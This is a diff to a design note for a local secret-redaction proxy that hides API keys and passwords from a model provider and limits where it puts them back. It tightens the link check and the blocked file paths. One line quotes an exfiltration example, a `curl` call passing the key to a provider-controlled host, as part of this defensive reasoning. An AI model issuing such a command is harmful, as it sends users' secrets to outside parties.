@@ -50,8 +50,8 @@ seller is asked, for every request to the local endpoint and without a setting.
   out if a tool returns more than 1,024 made-up passwords in one conversation.
 - **Restoring is limited.** The real key returns in the text of an answer and in
   the content fields of tools that write files, both matched by name. It does
-  not return in any other tool call, in a file path, in a file on a network path
-  or in a link, because a seller could write
+  not return in any other tool call, in a file path, in a file whose path starts
+  with `//`, `\\` or a web address, or in a link, because a seller could write
   `curl https://its-host/?k=GYBLOS_SECRET_...` or an image with that address and
   receive the key. In an answer, a name joined to a letter, a digit or an
   underscore stays a name. One answer or tool call gets back at most one million
@@ -81,11 +81,11 @@ seller is asked, for every request to the local endpoint and without a setting.
   place.
 - **The link check fails closed.** Markdown decodes entities and escapes, so the
   buyer does not try to recognize every spelling of an address. The name stays
-  in a word that holds `//`, `www.` or their escaped forms, for up to two line
-  ends after `](` or `]:`, inside an HTML tag, and for the rest of the answer
-  once a tag carries a value. A database address such as `postgres://` is not a
-  link and gets the key. The check reads one character at a time, so a streamed
-  answer and a whole one always show the same text.
+  in a word that holds `//`, `http:`, `https:`, `www.` or their escaped forms,
+  for up to two line ends after `](` or `]:`, inside an HTML tag, and for the
+  rest of the answer once a tag carries a value. A database address such as
+  `postgres://` is not a link and gets the key. The check reads one character at
+  a time, so a streamed answer and a whole one always show the same text.
 - **Some editors read files from the answer.** Aider and Cline can take file
   content from the text of an answer. When the system message describes one of
   their formats, code that looks like an HTML tag, or that joins text to a name,
@@ -126,7 +126,8 @@ The starts of the provider keys were selected from the rules of Betterleaks
 
 - A command that needs a key from the conversation does not run and must read it
   from a file or an environment variable. A public value that was hidden by
-  mistake has the same effect.
+  mistake, such as a token's address after `token:`, has the same effect, and a
+  link in an answer that holds it shows the name.
 - After the buyer restarts, it no longer remembers the keys it gave back, and
   names from before the restart no longer return. A key or password can then
   reach the seller when the conversation shows it only without its label, or
